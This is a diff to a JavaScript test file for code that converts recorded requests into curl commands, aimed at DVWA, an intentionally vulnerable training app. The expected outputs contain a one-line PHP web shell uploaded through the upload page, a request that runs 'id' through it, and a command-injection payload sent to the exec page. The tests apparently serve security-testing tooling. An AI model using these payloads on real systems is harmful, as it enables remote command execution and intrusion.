@@ -46,7 +46,7 @@ describe("convertStepsToCurl", () => {
     assert.equal(out[0].converted, true);
     assert.equal(
       out[0].curl,
-      `printf '%s' '<?php system($_GET["cmd"]); ?>' > 'iv14_cmd.php' && curl -i -X POST 'http://dvwa/vulnerabilities/upload/' -F 'uploaded=@iv14_cmd.php'`,
+      `curl -i -X POST 'http://dvwa/vulnerabilities/upload/' -F 'uploaded=@-;filename=iv14_cmd.php;type=application/x-php' <<< '<?php system($_GET["cmd"]); ?>'`,
     );
     assert.equal(out[1].converted, true);
     assert.equal(out[1].curl, "curl -i 'http://dvwa/hackable/uploads/iv14_cmd.php?cmd=id'");
@@ -142,5 +142,18 @@ describe("buildCurlFromPacket", () => {
       cmd,
       "curl -i -X POST 'http://dvwa/vulnerabilities/exec/' -b 'PHPSESSID=abc; security=low' -H 'Content-Type: application/x-www-form-urlencoded' --data-raw 'ip=127.0.0.1%3Bid&Submit=Submit'",
     );
+  });
+
+  it("preserves exact CRLF boundaries on a single line for multipart packets", () => {
+    const cmd = buildCurlFromPacket({
+      method: "POST",
+      url: "http://dvwa/vulnerabilities/upload/",
+      reqHead: "POST /vulnerabilities/upload/ HTTP/1.1\r\nContent-Type: multipart/form-data; boundary=---b1\r\n",
+      reqBody: "---b1\r\nContent-Disposition: form-data; name=\"uploaded\"; filename=\"cmd.php\"\r\n\r\n<?php system($_GET[\"cmd\"]); ?>\r\n---b1--\r\n",
+    });
+
+    assert.equal(cmd.includes("\n"), false);
+    assert.equal(cmd.includes("\\r\\n"), true);
+    assert.equal(cmd.includes("$_GET"), true);
   });
 });
